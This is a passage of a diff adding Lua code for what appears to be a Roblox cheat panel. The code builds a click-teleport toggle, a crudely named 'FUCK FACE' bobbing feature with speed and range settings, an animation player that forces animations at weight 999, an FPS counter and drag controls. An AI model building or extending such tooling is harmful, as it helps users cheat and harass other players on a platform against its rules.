+    local it=Instance.new("TextLabel",ico);it.Size=UDim2.new(1,0,1,0);it.BackgroundTransparency=1;it.Text="⊕";it.Font=Enum.Font.Code;it.TextSize=11;it.TextColor3=Color3.fromRGB(125,211,252)
+    local lt=Instance.new("TextLabel",tpExpBtn);lt.Size=UDim2.new(1,-54,1,0);lt.Position=UDim2.new(0,42,0,0);lt.BackgroundTransparency=1;lt.Text="click teleport";lt.Font=Enum.Font.Code;lt.TextSize=11;lt.TextColor3=Color3.fromRGB(148,163,184);lt.TextXAlignment=Enum.TextXAlignment.Left
+    local ar=Instance.new("TextLabel",tpExpBtn);ar.Size=UDim2.new(0,14,1,0);ar.Position=UDim2.new(1,-20,0,0);ar.BackgroundTransparency=1;ar.Text="▾";ar.Font=Enum.Font.Code;ar.TextSize=11;ar.TextColor3=Color3.fromRGB(51,65,85)
+    local tpContainer=Instance.new("Frame",scrollBody);tpContainer.Size=UDim2.new(1,0,0,0);tpContainer.BackgroundTransparency=1;tpContainer.BorderSizePixel=0;tpContainer.ClipsDescendants=true;tpContainer.LayoutOrder=12
+    local tcList=Instance.new("UIListLayout",tpContainer);tcList.Padding=UDim.new(0,6)
+    local tcPad=Instance.new("UIPadding",tpContainer);tcPad.PaddingTop=UDim.new(0,6);tcPad.PaddingBottom=UDim.new(0,4)
+    local infoCard=Instance.new("Frame",tpContainer);infoCard.Size=UDim2.new(1,0,0,82);infoCard.BackgroundColor3=Color3.fromRGB(125,211,252);infoCard.BackgroundTransparency=0.95;infoCard.BorderSizePixel=0;infoCard.LayoutOrder=1
+    newCorner(9,infoCard);newStroke(Color3.fromRGB(125,211,252),0.85,1,infoCard);newPad(9,9,12,12,infoCard)
+    local icList=Instance.new("UIListLayout",infoCard);icList.Padding=UDim.new(0,4)
+    local function infoRow(txt,order)
+        local r=Instance.new("Frame",infoCard);r.Size=UDim2.new(1,0,0,12);r.BackgroundTransparency=1;r.LayoutOrder=order
+        local dot=Instance.new("Frame",r);dot.Size=UDim2.new(0,4,0,4);dot.Position=UDim2.new(0,0,0.5,-2);dot.BackgroundColor3=Color3.fromRGB(125,211,252);dot.BorderSizePixel=0;newCorner(99,dot)
+        local tl=Instance.new("TextLabel",r);tl.Size=UDim2.new(1,-9,1,0);tl.Position=UDim2.new(0,9,0,0);tl.BackgroundTransparency=1;tl.Text=txt;tl.Font=Enum.Font.Code;tl.TextSize=9;tl.TextColor3=Color3.fromRGB(100,116,139);tl.TextXAlignment=Enum.TextXAlignment.Left
+    end
+    infoRow("equip from backpack to activate",1);infoRow("click any surface to teleport",2);infoRow("spawns +2.5 studs above hit pos",3)
+    local tpLedRow=Instance.new("Frame",infoCard);tpLedRow.Size=UDim2.new(1,0,0,12);tpLedRow.BackgroundTransparency=1;tpLedRow.LayoutOrder=4
+    local tpLed=Instance.new("Frame",tpLedRow);tpLed.Size=UDim2.new(0,6,0,6);tpLed.Position=UDim2.new(0,0,0.5,-3);tpLed.BackgroundColor3=Color3.fromRGB(30,41,59);tpLed.BorderSizePixel=0;newCorner(99,tpLed)
+    local tpStateTxt=Instance.new("TextLabel",tpLedRow);tpStateTxt.Size=UDim2.new(1,-11,1,0);tpStateTxt.Position=UDim2.new(0,11,0,0);tpStateTxt.BackgroundTransparency=1;tpStateTxt.Text="tool not equipped";tpStateTxt.Font=Enum.Font.Code;tpStateTxt.TextSize=9;tpStateTxt.TextColor3=Color3.fromRGB(51,65,85);tpStateTxt.TextXAlignment=Enum.TextXAlignment.Left
+    local tpActBtn=Instance.new("TextButton",tpContainer);tpActBtn.Size=UDim2.new(1,0,0,40);tpActBtn.BackgroundColor3=Color3.fromRGB(255,255,255);tpActBtn.BackgroundTransparency=0.97;tpActBtn.BorderSizePixel=0;tpActBtn.Text="";tpActBtn.LayoutOrder=2
+    newCorner(9,tpActBtn);local tpAStroke=newStroke(Color3.fromRGB(255,255,255),0.94,1,tpActBtn)
+    local tpAIco=Instance.new("Frame",tpActBtn);tpAIco.Size=UDim2.new(0,24,0,24);tpAIco.Position=UDim2.new(0,9,0.5,-12);tpAIco.BackgroundColor3=Color3.fromRGB(8,32,44);tpAIco.BorderSizePixel=0;newCorner(6,tpAIco)
+    local tpAIt=Instance.new("TextLabel",tpAIco);tpAIt.Size=UDim2.new(1,0,1,0);tpAIt.BackgroundTransparency=1;tpAIt.Text="+";tpAIt.Font=Enum.Font.Code;tpAIt.TextSize=13;tpAIt.TextColor3=Color3.fromRGB(125,211,252)
+    local tpALt=Instance.new("TextLabel",tpActBtn);tpALt.Size=UDim2.new(1,-44,1,0);tpALt.Position=UDim2.new(0,42,0,0);tpALt.BackgroundTransparency=1;tpALt.Text="give tp tool";tpALt.Font=Enum.Font.Code;tpALt.TextSize=11;tpALt.TextColor3=Color3.fromRGB(148,163,184);tpALt.TextXAlignment=Enum.TextXAlignment.Left
+    tpActBtn.MouseEnter:Connect(function() TweenService:Create(tpActBtn,TweenInfo.new(.15),{BackgroundTransparency=.93}):Play();tpALt.TextColor3=Color3.fromRGB(226,232,240) end)
+    tpActBtn.MouseLeave:Connect(function() TweenService:Create(tpActBtn,TweenInfo.new(.15),{BackgroundTransparency=.97}):Play();tpALt.TextColor3=Color3.fromRGB(148,163,184) end)
+    local tpActive=false
+    tpActBtn.MouseButton1Click:Connect(function()
+        clik();tpActive=not tpActive
+        if tpActive then
+            giveTpTool();tpLed.BackgroundColor3=Color3.fromRGB(125,211,252);tpStateTxt.Text="tool in backpack";tpStateTxt.TextColor3=Color3.fromRGB(125,211,252);tpALt.Text="remove tp tool";tpAIt.Text="−"
+            TweenService:Create(tpAStroke,TweenInfo.new(.2),{Transparency=0.55,Color=Color3.fromRGB(125,211,252)}):Play()
+            setStatus("tp tool → given",Color3.fromRGB(125,211,252))
+        else
+            removeTpTool();tpLed.BackgroundColor3=Color3.fromRGB(30,41,59);tpStateTxt.Text="tool not equipped";tpStateTxt.TextColor3=Color3.fromRGB(51,65,85);tpALt.Text="give tp tool";tpAIt.Text="+"
+            TweenService:Create(tpAStroke,TweenInfo.new(.2),{Transparency=0.94,Color=Color3.fromRGB(255,255,255)}):Play()
+            setStatus("tp tool → removed",Color3.fromRGB(248,113,113))
+        end
+    end)
+    local tpOpen=false
+    tpExpBtn.MouseEnter:Connect(function() TweenService:Create(tpExpBtn,TweenInfo.new(.15),{BackgroundTransparency=.93}):Play() end)
+    tpExpBtn.MouseLeave:Connect(function() TweenService:Create(tpExpBtn,TweenInfo.new(.15),{BackgroundTransparency=.97}):Play() end)
+    tpExpBtn.MouseButton1Click:Connect(function()
+        clik();tpOpen=not tpOpen
+        local h=tpOpen and (tcList.AbsoluteContentSize.Y+10) or 0
+        TweenService:Create(tpContainer,TweenInfo.new(.28,Enum.EasingStyle.Quart,Enum.EasingDirection.Out),{Size=UDim2.new(1,0,0,h)}):Play()
+        TweenService:Create(ar,TweenInfo.new(.25,Enum.EasingStyle.Quart),{Rotation=tpOpen and 180 or 0}):Play()
+        if not tpOpen then TweenService:Create(tpStroke,TweenInfo.new(.2),{Transparency=0.94,Color=Color3.fromRGB(255,255,255)}):Play()
+        else TweenService:Create(tpStroke,TweenInfo.new(.2),{Transparency=0.6,Color=Color3.fromRGB(125,211,252)}):Play() end
+    end)
+end
+
+-----------------------------------------------------------------------
+-- FUCK FACE (bobber)
+-----------------------------------------------------------------------
+makeDivider(13);makeSection("FUCK FACE",14)
+local bobExpBtn=Instance.new("TextButton",scrollBody);bobExpBtn.Size=UDim2.new(1,0,0,40);bobExpBtn.BackgroundColor3=Color3.fromRGB(255,255,255);bobExpBtn.BackgroundTransparency=0.97;bobExpBtn.BorderSizePixel=0;bobExpBtn.Text="";bobExpBtn.LayoutOrder=15
+newCorner(9,bobExpBtn);local bobStroke=newStroke(Color3.fromRGB(255,255,255),0.94,1,bobExpBtn)
+do
+    local ico=Instance.new("Frame",bobExpBtn);ico.Size=UDim2.new(0,24,0,24);ico.Position=UDim2.new(0,9,0.5,-12);ico.BackgroundColor3=Color3.fromRGB(13,40,30);ico.BorderSizePixel=0;newCorner(6,ico)
+    local it=Instance.new("TextLabel",ico);it.Size=UDim2.new(1,0,1,0);it.BackgroundTransparency=1;it.Text="Z";it.Font=Enum.Font.Code;it.TextSize=11;it.TextColor3=Color3.fromRGB(52,211,153)
+    local lt=Instance.new("TextLabel",bobExpBtn);lt.Size=UDim2.new(1,-54,1,0);lt.Position=UDim2.new(0,42,0,0);lt.BackgroundTransparency=1;lt.Text="fuck face settings";lt.Font=Enum.Font.Code;lt.TextSize=11;lt.TextColor3=Color3.fromRGB(148,163,184);lt.TextXAlignment=Enum.TextXAlignment.Left
+    local ar=Instance.new("TextLabel",bobExpBtn);ar.Size=UDim2.new(0,14,1,0);ar.Position=UDim2.new(1,-20,0,0);ar.BackgroundTransparency=1;ar.Text="▾";ar.Font=Enum.Font.Code;ar.TextSize=11;ar.TextColor3=Color3.fromRGB(51,65,85)
+    local bobContainer=Instance.new("Frame",scrollBody);bobContainer.Size=UDim2.new(1,0,0,0);bobContainer.BackgroundTransparency=1;bobContainer.BorderSizePixel=0;bobContainer.ClipsDescendants=true;bobContainer.LayoutOrder=16
+    local bcList=Instance.new("UIListLayout",bobContainer);bcList.Padding=UDim.new(0,6)
+    local bcPad=Instance.new("UIPadding",bobContainer);bcPad.PaddingTop=UDim.new(0,6);bcPad.PaddingBottom=UDim.new(0,4)
+
+    local function makeDropdown(lbl,order,opts,defaultIdx,onChange)
+        local row=Instance.new("Frame",bobContainer);row.Size=UDim2.new(1,0,0,32);row.BackgroundTransparency=1;row.BorderSizePixel=0;row.LayoutOrder=order
+        local rl=Instance.new("TextLabel",row);rl.Size=UDim2.new(0,44,1,0);rl.BackgroundTransparency=1;rl.Text=lbl;rl.Font=Enum.Font.Code;rl.TextSize=9;rl.TextColor3=Color3.fromRGB(71,85,105);rl.TextXAlignment=Enum.TextXAlignment.Left
+        local bg=Instance.new("Frame",row);bg.Size=UDim2.new(1,-48,0,28);bg.Position=UDim2.new(0,48,0.5,-14);bg.BackgroundColor3=Color3.fromRGB(255,255,255);bg.BackgroundTransparency=0.96;bg.BorderSizePixel=0;newCorner(7,bg);newStroke(Color3.fromRGB(255,255,255),0.91,1,bg)
+        local vl=Instance.new("TextLabel",bg);vl.Size=UDim2.new(1,-20,1,0);vl.Position=UDim2.new(0,9,0,0);vl.BackgroundTransparency=1;vl.Text=opts[defaultIdx][2];vl.Font=Enum.Font.Code;vl.TextSize=10;vl.TextColor3=Color3.fromRGB(226,232,240);vl.TextXAlignment=Enum.TextXAlignment.Left
+        local cl=Instance.new("TextLabel",bg);cl.Size=UDim2.new(0,12,1,0);cl.Position=UDim2.new(1,-14,0,0);cl.BackgroundTransparency=1;cl.Text="▾";cl.Font=Enum.Font.Code;cl.TextSize=9;cl.TextColor3=Color3.fromRGB(51,65,85)
+        local dropF=Instance.new("Frame",gui);dropF.BackgroundColor3=Color3.fromRGB(12,12,22);dropF.BackgroundTransparency=0.04;dropF.BorderSizePixel=0;dropF.ZIndex=20;dropF.Visible=false;dropF.Size=UDim2.new(0,1,0,1);newCorner(8,dropF);newStroke(Color3.fromRGB(255,255,255),0.88,1,dropF)
+        local dList=Instance.new("UIListLayout",dropF);dList.SortOrder=Enum.SortOrder.LayoutOrder
+        local items={}
+        for idx,opt in ipairs(opts) do
+            local item=Instance.new("TextButton",dropF);item.Size=UDim2.new(1,0,0,28);item.BackgroundColor3=Color3.fromRGB(255,255,255);item.BackgroundTransparency=1;item.BorderSizePixel=0;item.Text=opt[2];item.Font=Enum.Font.Code;item.TextSize=10;item.TextColor3=idx==defaultIdx and Color3.fromRGB(52,211,153) or Color3.fromRGB(100,116,139);item.TextXAlignment=Enum.TextXAlignment.Left;item.ZIndex=21;item.LayoutOrder=idx
+            local ip=Instance.new("UIPadding",item);ip.PaddingLeft=UDim.new(0,10)
+            item.MouseEnter:Connect(function() item.BackgroundTransparency=0.92 end)
+            item.MouseLeave:Connect(function() item.BackgroundTransparency=1 end)
+            item.MouseButton1Click:Connect(function()
+                vl.Text=opt[2]
+                for _,it2 in ipairs(items) do it2.TextColor3=Color3.fromRGB(100,116,139) end
+                item.TextColor3=Color3.fromRGB(52,211,153);dropF.Visible=false;onChange(opt[1])
+                setStatus(lbl.." → "..tostring(opt[1]),Color3.fromRGB(52,211,153))
+            end)
+            table.insert(items,item)
+        end
+        local isDOpen=false
+        local trig=Instance.new("TextButton",bg);trig.Size=UDim2.new(1,0,1,0);trig.BackgroundTransparency=1;trig.Text="";trig.ZIndex=5
+        trig.MouseButton1Click:Connect(function()
+            isDOpen=not isDOpen
+            if isDOpen then
+                local abs=bg.AbsolutePosition;local sz=bg.AbsoluteSize
+                dropF.Size=UDim2.new(0,sz.X,0,#opts*28+4);dropF.Position=UDim2.new(0,abs.X,0,abs.Y+sz.Y+2);dropF.Visible=true
+            else dropF.Visible=false end
+        end)
+    end
+
+    makeDropdown("speed",1,{{10,"10 — slow"},{20,"20 — default"},{35,"35 — fast"},{60,"60 — rapid"},{100,"100 — insane"}},2,function(val) bobSpeed=val end)
+    makeDropdown("range",2,{{0.3,"0.3 — tight"},{0.6,"0.6 — default"},{1.0,"1.0 — wide"},{1.8,"1.8 — extreme"},{3.0,"3.0 — chaos"}},2,function(val) bobRange=val end)
+
+    local bobOpen=false
+    bobExpBtn.MouseEnter:Connect(function() TweenService:Create(bobExpBtn,TweenInfo.new(.15),{BackgroundTransparency=.93}):Play() end)
+    bobExpBtn.MouseLeave:Connect(function() TweenService:Create(bobExpBtn,TweenInfo.new(.15),{BackgroundTransparency=.97}):Play() end)
+    bobExpBtn.MouseButton1Click:Connect(function()
+        clik();bobOpen=not bobOpen
+        local h=bobOpen and (bcList.AbsoluteContentSize.Y+10) or 0
+        TweenService:Create(bobContainer,TweenInfo.new(.28,Enum.EasingStyle.Quart,Enum.EasingDirection.Out),{Size=UDim2.new(1,0,0,h)}):Play()
+        TweenService:Create(ar,TweenInfo.new(.25,Enum.EasingStyle.Quart),{Rotation=bobOpen and 180 or 0}):Play()
+        if bobOpen then TweenService:Create(bobStroke,TweenInfo.new(.2),{Transparency=0.55,Color=Color3.fromRGB(52,211,153)}):Play()
+        else TweenService:Create(bobStroke,TweenInfo.new(.2),{Transparency=0.94,Color=Color3.fromRGB(255,255,255)}):Play() end
+    end)
+end
+
+-----------------------------------------------------------------------
+-- ANIMATIONS
+-----------------------------------------------------------------------
+makeDivider(17);makeSection("ANIMATIONS",18)
+local animExpBtn=Instance.new("TextButton",scrollBody);animExpBtn.Size=UDim2.new(1,0,0,40);animExpBtn.BackgroundColor3=Color3.fromRGB(255,255,255);animExpBtn.BackgroundTransparency=0.97;animExpBtn.BorderSizePixel=0;animExpBtn.Text="";animExpBtn.LayoutOrder=19
+newCorner(9,animExpBtn);local animStroke=newStroke(Color3.fromRGB(255,255,255),0.94,1,animExpBtn)
+do
+    local ico=Instance.new("Frame",animExpBtn);ico.Size=UDim2.new(0,24,0,24);ico.Position=UDim2.new(0,9,0.5,-12);ico.BackgroundColor3=Color3.fromRGB(50,38,8);ico.BorderSizePixel=0;newCorner(6,ico)
+    local it=Instance.new("TextLabel",ico);it.Size=UDim2.new(1,0,1,0);it.BackgroundTransparency=1;it.Text="▶";it.Font=Enum.Font.Code;it.TextSize=11;it.TextColor3=Color3.fromRGB(251,191,36)
+    local lt=Instance.new("TextLabel",animExpBtn);lt.Size=UDim2.new(1,-54,1,0);lt.Position=UDim2.new(0,42,0,0);lt.BackgroundTransparency=1;lt.Text="anim player";lt.Font=Enum.Font.Code;lt.TextSize=11;lt.TextColor3=Color3.fromRGB(148,163,184);lt.TextXAlignment=Enum.TextXAlignment.Left
+    local ar=Instance.new("TextLabel",animExpBtn);ar.Size=UDim2.new(0,14,1,0);ar.Position=UDim2.new(1,-20,0,0);ar.BackgroundTransparency=1;ar.Text="▾";ar.Font=Enum.Font.Code;ar.TextSize=11;ar.TextColor3=Color3.fromRGB(51,65,85)
+    local animContainer=Instance.new("Frame",scrollBody);animContainer.Size=UDim2.new(1,0,0,0);animContainer.BackgroundTransparency=1;animContainer.BorderSizePixel=0;animContainer.ClipsDescendants=true;animContainer.LayoutOrder=20
+    local acList=Instance.new("UIListLayout",animContainer);acList.Padding=UDim.new(0,6)
+    local acPad=Instance.new("UIPadding",animContainer);acPad.PaddingTop=UDim.new(0,6);acPad.PaddingBottom=UDim.new(0,4)
+
+    local searchBox=Instance.new("TextBox",animContainer);searchBox.Size=UDim2.new(1,0,0,30);searchBox.BackgroundColor3=Color3.fromRGB(255,255,255);searchBox.BackgroundTransparency=0.96;searchBox.BorderSizePixel=0;searchBox.LayoutOrder=1;searchBox.PlaceholderText="search animations...";searchBox.PlaceholderColor3=Color3.fromRGB(30,41,59);searchBox.Text="";searchBox.Font=Enum.Font.Code;searchBox.TextSize=10;searchBox.TextColor3=Color3.fromRGB(226,232,240);searchBox.ClearTextOnFocus=false;newCorner(7,searchBox);newStroke(Color3.fromRGB(255,255,255),0.91,1,searchBox)
+    local sp=Instance.new("UIPadding",searchBox);sp.PaddingLeft=UDim.new(0,9)
+
+    local stopRow=Instance.new("Frame",animContainer);stopRow.Size=UDim2.new(1,0,0,26);stopRow.BackgroundTransparency=1;stopRow.LayoutOrder=2
+    local stopBtn=Instance.new("TextButton",stopRow);stopBtn.Size=UDim2.new(0,72,1,0);stopBtn.BackgroundColor3=Color3.fromRGB(248,113,113);stopBtn.BackgroundTransparency=0.88;stopBtn.BorderSizePixel=0;stopBtn.Text="stop all";stopBtn.Font=Enum.Font.Code;stopBtn.TextSize=9;stopBtn.TextColor3=Color3.fromRGB(248,113,113);newCorner(6,stopBtn);newStroke(Color3.fromRGB(248,113,113),0.8,1,stopBtn)
+    local nowPlayingLbl=Instance.new("TextLabel",stopRow);nowPlayingLbl.Size=UDim2.new(1,-80,1,0);nowPlayingLbl.Position=UDim2.new(0,78,0,0);nowPlayingLbl.BackgroundTransparency=1;nowPlayingLbl.Text="playing: none";nowPlayingLbl.Font=Enum.Font.Code;nowPlayingLbl.TextSize=9;nowPlayingLbl.TextColor3=Color3.fromRGB(30,41,59);nowPlayingLbl.TextXAlignment=Enum.TextXAlignment.Left
+
+    local animScrollFrame=Instance.new("ScrollingFrame",animContainer);animScrollFrame.Size=UDim2.new(1,0,0,190);animScrollFrame.CanvasSize=UDim2.new(0,0,0,0);animScrollFrame.ScrollBarThickness=3;animScrollFrame.ScrollBarImageColor3=Color3.fromRGB(255,255,255);animScrollFrame.ScrollBarImageTransparency=0.88;animScrollFrame.BackgroundTransparency=1;animScrollFrame.BorderSizePixel=0;animScrollFrame.LayoutOrder=3
+    local animGrid=Instance.new("UIGridLayout",animScrollFrame);animGrid.CellPadding=UDim2.new(0,5,0,5);animGrid.CellSize=UDim2.new(0,67,0,46);animGrid.SortOrder=Enum.SortOrder.LayoutOrder
+    animGrid:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function() animScrollFrame.CanvasSize=UDim2.new(0,0,0,animGrid.AbsoluteContentSize.Y) end)
+
+    local allAnimBtns={}
+    for _,anim in ipairs(animations) do
+        local ab=Instance.new("TextButton",animScrollFrame);ab.Size=UDim2.new(1,0,1,0);ab.BackgroundColor3=Color3.fromRGB(255,255,255);ab.BackgroundTransparency=0.97;ab.BorderSizePixel=0;ab.Text=anim.name;ab.Font=Enum.Font.Code;ab.TextSize=9;ab.TextWrapped=true;ab.TextColor3=Color3.fromRGB(71,85,105);newCorner(8,ab);newStroke(Color3.fromRGB(255,255,255),0.94,1,ab)
+        ab.MouseEnter:Connect(function() TweenService:Create(ab,TweenInfo.new(.13),{BackgroundTransparency=.92}):Play();ab.TextColor3=Color3.fromRGB(226,232,240) end)
+        ab.MouseLeave:Connect(function() if not ab:GetAttribute("playing") then TweenService:Create(ab,TweenInfo.new(.13),{BackgroundTransparency=.97}):Play();ab.TextColor3=Color3.fromRGB(71,85,105) end end)
+        ab.MouseButton1Click:Connect(function()
+            clik()
+            for id2,track in pairs(activeTracks) do if track then pcall(function() track:Stop() end) end end
+            activeTracks={}
+            for _,b in ipairs(allAnimBtns) do b:SetAttribute("playing",false);TweenService:Create(b,TweenInfo.new(.13),{BackgroundTransparency=.97}):Play();b.TextColor3=Color3.fromRGB(71,85,105) end
+            ab:SetAttribute("playing",true);TweenService:Create(ab,TweenInfo.new(.13),{BackgroundTransparency=.88}):Play();ab.TextColor3=Color3.fromRGB(251,191,36)
+            nowPlayingLbl.Text="playing: "..anim.name:gsub("\n"," ")
+            setStatus("playing: "..anim.name:gsub("\n"," "),Color3.fromRGB(251,191,36))
+            if player.Character then
+                local humanoid=player.Character:FindFirstChildOfClass("Humanoid")
+                if humanoid then
+                    local animation=Instance.new("Animation");animation.AnimationId="rbxassetid://"..anim.id
+                    local track=humanoid:LoadAnimation(animation);track:Play();track.Looped=anim.looped;track.TimePosition=anim.timepos;track:AdjustSpeed(anim.speed);track:AdjustWeight(999)
+                    activeTracks[anim.id]=track
+                    if anim.freezeonend then track.Stopped:Once(function() if humanoid and humanoid.Parent then humanoid.AutoRotate=false;humanoid.WalkSpeed=0;humanoid.JumpPower=0 end end) end
+                end
+            end
+        end)
+        table.insert(allAnimBtns,ab)
+    end
+
+    searchBox:GetPropertyChangedSignal("Text"):Connect(function()
+        local q=string.lower(searchBox.Text)
+        for _,ab in ipairs(allAnimBtns) do ab.Visible=q=="" or string.find(string.lower(ab.Text),q,1,true)~=nil end
+        animGrid:GetPropertyChangedSignal("AbsoluteContentSize"):Wait()
+        animScrollFrame.CanvasSize=UDim2.new(0,0,0,animGrid.AbsoluteContentSize.Y)
+    end)
+    stopBtn.MouseButton1Click:Connect(function()
+        clik()
+        for _,track in pairs(activeTracks) do if track then pcall(function() track:Stop() end) end end
+        activeTracks={}
+        for _,ab in ipairs(allAnimBtns) do ab:SetAttribute("playing",false);TweenService:Create(ab,TweenInfo.new(.13),{BackgroundTransparency=.97}):Play();ab.TextColor3=Color3.fromRGB(71,85,105) end
+        nowPlayingLbl.Text="playing: none";setStatus("stopped all",Color3.fromRGB(248,113,113))
+    end)
+
+    local animOpen=false
+    animExpBtn.MouseEnter:Connect(function() TweenService:Create(animExpBtn,TweenInfo.new(.15),{BackgroundTransparency=.93}):Play() end)
+    animExpBtn.MouseLeave:Connect(function() TweenService:Create(animExpBtn,TweenInfo.new(.15),{BackgroundTransparency=.97}):Play() end)
+    animExpBtn.MouseButton1Click:Connect(function()
+        clik();animOpen=not animOpen
+        local h=animOpen and (acList.AbsoluteContentSize.Y+10) or 0
+        TweenService:Create(animContainer,TweenInfo.new(.3,Enum.EasingStyle.Quart,Enum.EasingDirection.Out),{Size=UDim2.new(1,0,0,h)}):Play()
+        TweenService:Create(ar,TweenInfo.new(.25,Enum.EasingStyle.Quart),{Rotation=animOpen and 180 or 0}):Play()
+        if animOpen then TweenService:Create(animStroke,TweenInfo.new(.2),{Transparency=0.55,Color=Color3.fromRGB(251,191,36)}):Play()
+        else TweenService:Create(animStroke,TweenInfo.new(.2),{Transparency=0.94,Color=Color3.fromRGB(255,255,255)}):Play() end
+    end)
+end
+
+-----------------------------------------------------------------------
+-- FPS COUNTER
+-----------------------------------------------------------------------
+local fpsFrames, fpsLast = 0, tick()
+RunService.Heartbeat:Connect(function()
+    fpsFrames += 1
+    local now = tick()
+    if now - fpsLast >= 0.5 then
+        local fps = math.round(fpsFrames / (now - fpsLast))
+        fpsFrames = 0; fpsLast = now
+        local fpsStr = fps.." fps"
+        fpsTxt.Text = fpsStr; pFpsTxt.Text = fpsStr
+        local col = fps >= 55 and Color3.fromRGB(52,211,153) or fps >= 30 and Color3.fromRGB(251,191,36) or Color3.fromRGB(248,113,113)
+        fpsTxt.TextColor3 = col; fpsDot.BackgroundColor3 = col
+    end
+end)
+
+-----------------------------------------------------------------------
+-- CLOSE / MIN / REOPEN
+-----------------------------------------------------------------------
+local function showPill()
+    pillGui.Enabled = true
+    TweenService:Create(frame,TweenInfo.new(.22,Enum.EasingStyle.Quart,Enum.EasingDirection.In),{Size=UDim2.new(0,256,0,0),BackgroundTransparency=1}):Play()
+    task.delay(.22, function() gui.Enabled = false end)
+end
+local function hidePill()
+    gui.Enabled = true; frame.Size=UDim2.new(0,256,0,0); frame.BackgroundTransparency=1
+    TweenService:Create(frame,TweenInfo.new(.28,Enum.EasingStyle.Quart,Enum.EasingDirection.Out),{Size=UDim2.new(0,256,0,650),BackgroundTransparency=0.07}):Play()
+    pillGui.Enabled = false
+end
+closeBtn.MouseButton1Click:Connect(function() clik(); showPill() end)
+minBtn.MouseButton1Click:Connect(function() clik(); showPill() end)
+pReopen.MouseButton1Click:Connect(function() clik(); hidePill() end)
+
+-----------------------------------------------------------------------
+-- DRAG
+-----------------------------------------------------------------------
+local dragging, dragStart, startPos
+frame.InputBegan:Connect(function(inp)
+    if inp.UserInputType == Enum.UserInputType.MouseButton1 then dragging=true;dragStart=inp.Position;startPos=frame.Position end
+end)
+UIS.InputChanged:Connect(function(inp)
+    if dragging and inp.UserInputType==Enum.UserInputType.MouseMovement then
+        local d=inp.Position-dragStart
+        frame.Position=UDim2.new(startPos.X.Scale,startPos.X.Offset+d.X,startPos.Y.Scale,startPos.Y.Offset+d.Y)
+    end
+end)
+UIS.InputEnded:Connect(function(inp)
+    if inp.UserInputType==Enum.UserInputType.MouseButton1 then dragging=false end
+end)
+
+-----------------------------------------------------------------------
+-- LAUNCH
+-----------------------------------------------------------------------
+task.spawn(function()
+    runLoader(function()
+        gui.Enabled = true
+    end)
+end)
